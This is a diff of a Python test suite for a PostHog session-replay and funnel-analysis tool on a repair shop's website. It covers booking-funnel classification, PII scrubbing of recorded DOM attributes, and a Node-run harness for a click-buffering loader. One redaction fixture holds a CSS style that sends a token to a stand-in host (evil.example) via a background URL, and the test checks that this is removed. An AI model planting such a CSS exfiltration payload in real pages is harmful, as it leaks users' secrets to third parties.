@@ -107,13 +107,16 @@ class TestBlobV2Unpacking(unittest.TestCase):
             f'["win-1", {{"type": 3, "timestamp": {10**400}, "data": {{"source": 2}}}}]',
             '["win-1", {"type": 3, "timestamp": 1250, "data": {"source": 3, "y": 1e309}}]',
             f'["win-1", {{"type": 3, "timestamp": 1260, "data": {{"source": 3, "y": {10**400}}}}}]',
+            "42",
+            '"unexpected-scalar"',
+            '["win-1", []]',
             json.dumps(["win-1", bad_scroll]),
             json.dumps(["win-1", good_scroll]),
             json.dumps(["win-1", valid_a]),
         ]).encode("utf-8")
         events, stats = drs.unpack_blob_v2_bytes(raw)
         self.assertEqual([e["timestamp"] for e in events], [1000, 1200, 1250, 1260, 1300, 1500])
-        self.assertEqual(stats["parse_errors"], 4)
+        self.assertEqual(stats["parse_errors"], 7)
         self.assertEqual(stats["max_scroll_y"], 420)
         # Scrubbing normalises overflowing/non-finite numbers so strict RFC JSON serialization succeeds
         scrubbed = drs.scrub_rrweb_events(events)
@@ -217,24 +220,49 @@ class TestFunnelClassification(unittest.TestCase):
             self.assertTrue(res["lead_action"])
             self.assertNotIn("book", res["reached_stages"])
 
-    def test_wizard_conversion_book_repair_and_diagnostic_counted_as_book(self):
+    def test_wizard_conversion_book_repair_and_diagnostic_tracked_as_attempt_until_checkout_confirmed(self):
         for act in ("book_repair", "book_diagnostic"):
-            res = drs.classify_funnel_progress([
+            # Pre-checkout click alone (e.g., failed cart request) stays in price drop-off report
+            attempt_only = drs.classify_funnel_progress([
+                {"event": "wizard_entry"},
+                {"event": "wizard_resolution"},
+                {"event": "book_now_clicked"},
+                {"event": "wizard_conversion", "properties": {"action": act}},
+            ])
+            self.assertEqual(attempt_only["max_step"], "price")
+            self.assertEqual(attempt_only["drop_off_step"], "price")
+            self.assertFalse(attempt_only["converted"])
+            self.assertTrue(attempt_only["attempted_book"])
+            self.assertEqual(attempt_only["book_attempts"], 2)
+            self.assertFalse(attempt_only["lead_action"])
+            self.assertNotIn("book", attempt_only["reached_stages"])
+
+            # Confirmed checkout marks session as converted
+            confirmed = drs.classify_funnel_progress([
                 {"event": "wizard_entry"},
                 {"event": "wizard_resolution"},
                 {"event": "wizard_conversion", "properties": {"action": act}},
+                {"event": "checkout_redirected"},
             ])
-            self.assertEqual(res["max_step"], "book")
-            self.assertEqual(res["drop_off_step"], "none")
-            self.assertTrue(res["converted"])
-            self.assertFalse(res["lead_action"])
-            self.assertEqual(res["reached_stages"], ["device", "model", "fault", "price", "book"])
+            self.assertEqual(confirmed["max_step"], "book")
+            self.assertEqual(confirmed["drop_off_step"], "none")
+            self.assertTrue(confirmed["converted"])
+            self.assertTrue(confirmed["attempted_book"])
+            self.assertFalse(confirmed["lead_action"])
+            self.assertEqual(confirmed["reached_stages"], ["device", "model", "fault", "price", "book"])
 
-    def test_explicit_book_events_counted_as_book(self):
-        for ev in ("book_now_clicked", "wizard_proceed", "checkout_redirected", "purchase_completed"):
+    def test_confirmed_checkout_events_counted_as_book_while_click_attempts_stay_in_dropoff(self):
+        for ev in ("checkout_redirected", "Checkout Started", "Order Completed", "purchase_completed"):
             res = drs.classify_funnel_progress([{"event": ev}])
-            self.assertTrue(res["converted"], f"{ev} should count as book")
+            self.assertTrue(res["converted"], f"{ev} should count as confirmed book")
             self.assertEqual(res["max_step"], "book")
+
+        for attempt_ev in ("book_now_clicked", "proceed_to_checkout_clicked", "wizard_proceed"):
+            res = drs.classify_funnel_progress([{"event": attempt_ev}])
+            self.assertFalse(res["converted"], f"{attempt_ev} without checkout should remain unconfirmed")
+            self.assertEqual(res["max_step"], "price")
+            self.assertEqual(res["drop_off_step"], "price")
+            self.assertEqual(res["book_attempts"], 1)
 
     def test_failed_booking_validation_not_counted_as_conversion(self):
         res = drs.classify_funnel_progress([
@@ -271,6 +299,7 @@ class TestFunnelClassification(unittest.TestCase):
                         1,  # reached_fault
                         1,  # reached_price
                         0,  # reached_book
+                        1,  # book_attempts
                         1,  # lead_actions
                         1,  # has_out_of_area
                         1,  # has_rage_click
@@ -298,6 +327,7 @@ class TestFunnelClassification(unittest.TestCase):
                         0,
                         0,
                         0,
+                        0,
                         [],
                     ),
                 ]
@@ -313,6 +343,7 @@ class TestFunnelClassification(unittest.TestCase):
             "reached_fault",
             "reached_price",
             "reached_book",
+            "book_attempts",
             "has_out_of_area",
             "has_rage_click",
             "has_validation_fail",
@@ -335,13 +366,14 @@ class TestFunnelClassification(unittest.TestCase):
         self.assertEqual(s["validation_reasons"], ["invalid_postcode"])
         self.assertEqual(s["max_step"], "price")
         self.assertFalse(s["converted"])
+        self.assertTrue(s["attempted_book"])
         self.assertTrue(s["lead_action"])
 
         # Malformed HogQL row raises fixed error without echoing raw upstream value
         class BadRowPH:
             def hogql(self, sql, timeout=60):
                 return [
-                    ("0194b1d2-0001-7000-8000-000000000003", "2026-12-01T10:00:00Z", "SENSITIVE_UPSTREAM_VALUE") + (0,) * 18
+                    ("0194b1d2-0001-7000-8000-000000000003", "2026-12-01T10:00:00Z", "SENSITIVE_UPSTREAM_VALUE") + (0,) * 19
                 ]
 
         with self.assertRaises(RuntimeError) as ctx_bad:
@@ -425,6 +457,12 @@ class TestPiiRedactionAndPlainEnglish(unittest.TestCase):
                                 "attributes": {
                                     "id": "customer-jane-example",
                                     "class": "qw-input qw-jane-smith customer-jane-example",
+                                    "type": "Synthetic Customer Name",
+                                    "integrity": "Synthetic Customer Integrity",
+                                    "role": "customer-role-secret",
+                                    "media": "screen and (customer: Jane Example)",
+                                    "lang": "en-JaneExample",
+                                    "d": "M3 12 Jane Example Z",
                                     "style": '--customer-name: Alice Example; background: url(https://evil.example/track?token=CSS_SECRET_TOKEN); content: "Jane Smith"; color: red;',
                                     "value": "Jane Example",
                                     "placeholder": "Call 07700 900123",
@@ -438,9 +476,22 @@ class TestPiiRedactionAndPlainEnglish(unittest.TestCase):
                                 "tagName": "link",
                                 "attributes": {
                                     "id": "quote-section",
-                                    "rel": "stylesheet",
+                                    "rel": "stylesheet bad-rel-secret",
+                                    "type": "text/css",
+                                    "integrity": "sha384-AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA=",
                                     "href": "https://cdn.shopify.com/s/files/1/0123/t/4/assets/quote-wizard.css?v=07700900123",
                                 },
+                            },
+                            {
+                                "type": 2,
+                                "id": 12,
+                                "tagName": "path",
+                                "attributes": {
+                                    "d": "M3 12 L9 9 Z",
+                                    "fill": "none",
+                                    "stroke": "currentColor",
+                                },
+                                "extra_unknown_key": "Leaked Extra Name",
                             },
                             {
                                 "type": 2,
@@ -532,7 +583,8 @@ class TestPiiRedactionAndPlainEnglish(unittest.TestCase):
         blob = json.dumps(scrubbed)
         for leak in (
             "secretpass", "user:", "Jane Example", "jane-example", "Jane Smith", "qw-jane-smith",
-            "Alice Example", "--customer-name",
+            "Alice Example", "--customer-name", "Synthetic Customer", "customer-role-secret",
+            "en-JaneExample", "bad-rel-secret", "Leaked Extra Name", "extra_unknown_key",
             "Alistair", "Evelyn", "Clara", "Vance", "Hidden Name", "extra_secret", "Jos", "Garc", "Østergaard", "Åsa",
             "CSS_SECRET_TOKEN", "STYLE_TOKEN", "data-customer", "aria-description", "evil.example", "07700900123",
             "12 Baker Street", "42 High Road",
@@ -541,30 +593,39 @@ class TestPiiRedactionAndPlainEnglish(unittest.TestCase):
             self.assertNotIn(leak, blob)
         self.assertTrue(all(e["type"] <= 4 for e in scrubbed))
         self.assertTrue(all(e["data"].get("source") != 8 for e in scrubbed if e["type"] == 3))
-        # Verify structural keys, approved id/class, scrubbed inline style, CDN CSS path, and <style> block
+        # Verify structural keys, approved id/class, scrubbed inline style, valid SRI/SVG attrs, CDN CSS path, and <style> block
         self.assertEqual(scrubbed[0]["type"], 4)
         self.assertEqual(scrubbed[0]["data"]["width"], 390)
         self.assertEqual(scrubbed[0]["data"]["href"], "https://icorrect.co.uk/pages/[redacted]")
         self.assertEqual(scrubbed[1]["data"]["node"]["childNodes"][0]["tagName"], "input")
         self.assertEqual(scrubbed[1]["data"]["node"]["childNodes"][0]["attributes"]["class"], "qw-input")
         self.assertNotIn("id", scrubbed[1]["data"]["node"]["childNodes"][0]["attributes"])
+        self.assertNotIn("type", scrubbed[1]["data"]["node"]["childNodes"][0]["attributes"])
+        self.assertNotIn("integrity", scrubbed[1]["data"]["node"]["childNodes"][0]["attributes"])
         self.assertIn("color: red;", scrubbed[1]["data"]["node"]["childNodes"][0]["attributes"]["style"])
         self.assertEqual(
             scrubbed[1]["data"]["node"]["childNodes"][1]["attributes"]["href"],
             "https://cdn.shopify.com/s/files/1/0123/t/4/assets/quote-wizard.css",
         )
         self.assertEqual(scrubbed[1]["data"]["node"]["childNodes"][1]["attributes"]["id"], "quote-section")
+        self.assertEqual(scrubbed[1]["data"]["node"]["childNodes"][1]["attributes"]["rel"], "stylesheet")
+        self.assertEqual(scrubbed[1]["data"]["node"]["childNodes"][1]["attributes"]["type"], "text/css")
         self.assertEqual(
-            scrubbed[1]["data"]["node"]["childNodes"][2]["attributes"]["src"],
+            scrubbed[1]["data"]["node"]["childNodes"][1]["attributes"]["integrity"],
+            "sha384-AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA=",
+        )
+        self.assertEqual(scrubbed[1]["data"]["node"]["childNodes"][2]["attributes"]["d"], "M3 12 L9 9 Z")
+        self.assertEqual(
+            scrubbed[1]["data"]["node"]["childNodes"][3]["attributes"]["src"],
             "https://cdn.shopify.com/[asset]",
         )
         self.assertEqual(
-            scrubbed[1]["data"]["node"]["childNodes"][3]["attributes"]["href"],
+            scrubbed[1]["data"]["node"]["childNodes"][4]["attributes"]["href"],
             "https://cdn.shopify.com/[asset]",
         )
-        self.assertEqual(scrubbed[1]["data"]["node"]["childNodes"][6]["attributes"]["href"], "https://[external-origin]")
-        self.assertIn(".btn-dark { color: #000;", scrubbed[1]["data"]["node"]["childNodes"][7]["childNodes"][0]["textContent"])
-        self.assertNotIn("customer-alice-example", scrubbed[1]["data"]["node"]["childNodes"][7]["childNodes"][0]["textContent"])
+        self.assertEqual(scrubbed[1]["data"]["node"]["childNodes"][7]["attributes"]["href"], "https://[external-origin]")
+        self.assertIn(".btn-dark { color: #000;", scrubbed[1]["data"]["node"]["childNodes"][8]["childNodes"][0]["textContent"])
+        self.assertNotIn("customer-alice-example", scrubbed[1]["data"]["node"]["childNodes"][8]["childNodes"][0]["textContent"])
         self.assertEqual(scrubbed[2]["data"]["source"], 5)
         self.assertFalse(scrubbed[2]["data"]["isChecked"])
 
@@ -676,6 +737,13 @@ class TestSafeErrorHandlingAndTransportFailures(unittest.TestCase):
         self.assertEqual(sparse_calls, [("0", "0"), ("25", "25")])
         self.assertEqual(len(events3), 2)
         self.assertFalse(stats3["partial"])
+
+        # Malformed successful discovery payloads raise fixed parse error (never [] or TypeError)
+        for bad_body in (b"42", b'{"sources": 42}', b'{"sources": ["not-a-dict"]}'):
+            with mock.patch.object(client, "get_bytes", return_value=bad_body):
+                with self.assertRaises(RuntimeError) as ctx_mal:
+                    client.fetch_session_blob_keys("abc")
+            self.assertEqual(str(ctx_mal.exception), "PostHog replay response parse failed")
 
     def test_slack_transport_error_falls_through_to_next_token_without_leaking_secrets(self):
         creds = {
@@ -992,44 +1060,108 @@ class TestCroEventsAssetAndSnippet(unittest.TestCase):
         self.assertIn("data-template-suffix", snippet)
         self.assertNotIn("\u2014", snippet)
         self.assertNotIn("\u2013", snippet)
-        self.assertLess(len(snippet), 900)
+        self.assertLess(len(snippet), 1500)
 
         # Verify layout/theme.liquid does not override PostHog's project heatmap setting
         theme_src = (REPO_ROOT / "layout" / "theme.liquid").read_text(encoding="utf-8")
         self.assertNotIn("enable_heatmaps", theme_src)
         self.assertIn("__icorrectFlushCroQueue", theme_src)
 
-        # Exercise loader callbacks with a throwing appendChild to prove errors never escape
+        # Exercise loader callbacks with a throwing appendChild AND verify early CTA clicks
+        # are buffered before idle load, replayed once when posthog-cro-events.js loads, and not double-counted
         rendered_js = (
             snippet.split("<script>", 1)[1].split("</script>", 1)[0]
             .replace("{{ 'posthog-cro-events.js' | asset_url | json }}", '"/assets/posthog-cro-events.js"')
             .replace("{{ template.name | default: '' | json }}", '"page"')
             .replace("{{ template.suffix | default: '' | json }}", '""')
         )
+        asset_path = REPO_ROOT / "assets" / "posthog-cro-events.js"
         loader_harness = """
+const fs = require('fs');
 const vm = require('vm');
-const code = process.argv[1];
+const snippetCode = process.argv[1];
+const assetCode = fs.readFileSync(process.argv[2], 'utf8');
 let loadCb = null;
 let idleCb = null;
+const clickListeners = [];
+const captured = [];
+const fakeSection = { id: 'starting-prices', tagName: 'SECTION' };
+const fakeQuoteBtn = {
+  tagName: 'A',
+  nodeType: 1,
+  classList: { contains: (c) => c === 'btn-dark' },
+  getAttribute: (k) => (k === 'href' ? '#quote-section' : null),
+  childNodes: [{ nodeType: 3, nodeValue: 'Get a Quote' }],
+  parentElement: fakeSection,
+  closest: function () { return this; },
+};
 const sandbox = {
+  URL,
+  URLSearchParams,
+  setTimeout: (fn) => 1,
+  location: { origin: 'https://icorrect.co.uk', pathname: '/pages/prices', search: '' },
   document: {
     readyState: 'loading',
+    referrer: '',
+    body: {},
+    documentElement: { clientWidth: 390, clientHeight: 844 },
+    currentScript: { getAttribute: (k) => (k === 'data-template-name' ? 'page' : '') },
+    querySelector: () => null,
+    querySelectorAll: () => [],
     createElement: () => ({ setAttribute: () => {} }),
     head: { appendChild: () => { throw new Error('DOM insert failed'); } },
+    addEventListener: (ev, fn) => { if (ev === 'click') clickListeners.push(fn); },
+    removeEventListener: (ev, fn) => {
+      if (ev === 'click') {
+        const idx = clickListeners.indexOf(fn);
+        if (idx !== -1) clickListeners.splice(idx, 1);
+      }
+    },
   },
   window: {
+    innerWidth: 390,
+    innerHeight: 844,
+    location: { origin: 'https://icorrect.co.uk', pathname: '/pages/prices', search: '' },
     addEventListener: (ev, fn) => { if (ev === 'load') loadCb = fn; },
+    posthog: {
+      __loaded: true,
+      capture: (name, props) => captured.push({ name, props }),
+    },
   },
   requestIdleCallback: (fn) => { idleCb = fn; },
 };
 sandbox.window.requestIdleCallback = sandbox.requestIdleCallback;
-vm.runInNewContext(code, sandbox);
+vm.runInNewContext(snippetCode, sandbox);
+// Simulate early CTA click BEFORE window.load + idle load
+clickListeners.slice().forEach((fn) => fn({ target: fakeQuoteBtn }));
+const bufferedBeforeLoad = (sandbox.window.__icorrectEarlyClicks || []).length;
 loadCb();
 idleCb();
-console.log('OK');
+// Now simulate asset load
+vm.runInNewContext(assetCode, sandbox);
+// Simulate a second click AFTER asset load (should fire once, not twice!)
+clickListeners.slice().forEach((fn) => fn({ target: fakeQuoteBtn }));
+const ctaEvents = captured.filter((e) => e.name === 'cro_cta_clicked');
+console.log(JSON.stringify({
+  bufferedBeforeLoad,
+  listenerCountAfterLoad: clickListeners.length,
+  ctaCount: ctaEvents.length,
+  firstLabel: ctaEvents[0] && ctaEvents[0].props.label,
+  firstHref: ctaEvents[0] && ctaEvents[0].props.href,
+}));
 """
-        proc = subprocess.run(["node", "-e", loader_harness, rendered_js], check=True, capture_output=True, text=True)
-        self.assertEqual(proc.stdout.strip(), "OK")
+        proc = subprocess.run(
+            ["node", "-e", loader_harness, rendered_js, str(asset_path)],
+            check=True,
+            capture_output=True,
+            text=True,
+        )
+        res = json.loads(proc.stdout)
+        self.assertEqual(res["bufferedBeforeLoad"], 1)
+        self.assertEqual(res["listenerCountAfterLoad"], 1)
+        self.assertEqual(res["ctaCount"], 2)
+        self.assertEqual(res["firstLabel"], "get_a_quote")
+        self.assertEqual(res["firstHref"], "#quote-section")
 
     def test_cro_js_threshold_and_pii_allowlists_in_node(self):
         asset_path = REPO_ROOT / "assets" / "posthog-cro-events.js"
@@ -1231,6 +1363,7 @@ console.log(JSON.stringify({ captured, regOnce, reg, after1Pct, unobs1Pct, after
         self.assertTrue(cro_ev["distinct_id"].startswith("cro-"))
         self.assertEqual(cro_ev["properties"]["distinct_id"], cro_ev["distinct_id"])
         self.assertFalse(cro_ev["properties"]["$process_person_profile"])
+        self.assertTrue(cro_ev["properties"]["$geoip_disable"])
         self.assertEqual(cro_ev["properties"]["token"], "phc_TestProjectToken123456")
         self.assertEqual(cro_ev["properties"]["$referrer"], "https://[external]")
         self.assertNotIn("$device_id", cro_ev["properties"])
@@ -1263,6 +1396,7 @@ console.log(JSON.stringify({ captured, regOnce, reg, after1Pct, unobs1Pct, after
         # Heatmap keeps distinct known public pages separate, drops unknown routes, and rebuilds points strictly
         hm_props = out["cleanedHeatmap"]["properties"]
         self.assertEqual(hm_props["token"], "phc_TestProjectToken123456")
+        self.assertTrue(hm_props["$geoip_disable"])
         self.assertEqual(hm_props["$current_url"], "https://icorrect.co.uk/pages/our-services")
         self.assertEqual(hm_props["$referrer"], "https://google.com")
         self.assertNotIn("utm_source", hm_props)
